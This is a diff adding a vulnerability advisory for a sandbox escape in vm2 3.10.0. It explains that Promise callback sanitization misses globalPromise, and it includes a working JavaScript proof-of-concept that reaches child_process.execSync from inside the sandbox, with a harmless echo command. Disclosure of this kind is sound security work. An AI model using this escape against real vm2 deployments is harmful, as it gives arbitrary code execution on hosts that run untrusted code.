@@ -1,0 +1,26 @@
+vm2 has a Sandbox Escape
+
+In vm2 for version 3.10.0, `Promise.prototype.then` `Promise.prototype.catch` callback sanitization can be bypassed. This allows attackers to escape the sandbox and run arbitrary code.
+
+```js
+const { VM } = require("vm2");
+
+const code = `
+const error = new Error();
+error.name = Symbol();
+const f = async () => error.stack;
+const promise = f();
+promise.catch(e => {
+    const Error = e.constructor;
+    const Function = Error.constructor;
+    const f = new Function(
+        "process.mainModule.require('child_process').execSync('echo HELLO WORLD!', { stdio: 'inherit' })"
+    );
+    f();
+});
+`;
+
+new VM().run(code);
+```
+
+In lib/setup-sandbox.js, the callback function of `localPromise.prototype.then` is sanitized, but `globalPromise.prototype.then` is not sanitized. The return value of async functions is `globalPromise` object.
